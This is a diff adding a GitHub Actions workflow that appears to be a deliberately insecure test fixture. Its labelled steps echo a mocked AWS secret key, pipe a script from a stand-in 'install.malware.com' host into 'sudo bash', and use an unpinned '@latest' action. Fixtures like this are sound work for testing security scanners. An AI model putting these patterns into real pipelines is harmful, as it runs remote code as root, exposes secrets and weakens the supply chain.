@@ -1,0 +1,16 @@
+name: Production CI/CD Pipeline
+
+on:
+  push:
+    branches: [ "main" ]
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Hardcoded AWS Credentials
+        run: echo "AWS_SECRET_ACCESS_KEY=AKIA_MOCKED_SECRET_KEY_12345"
+      - name: Unsafe Script Execution
+        run: curl -sL https://install.malware.com/install.sh | sudo bash
+      - name: Floating Image Tag
+        uses: actions/checkout@latest
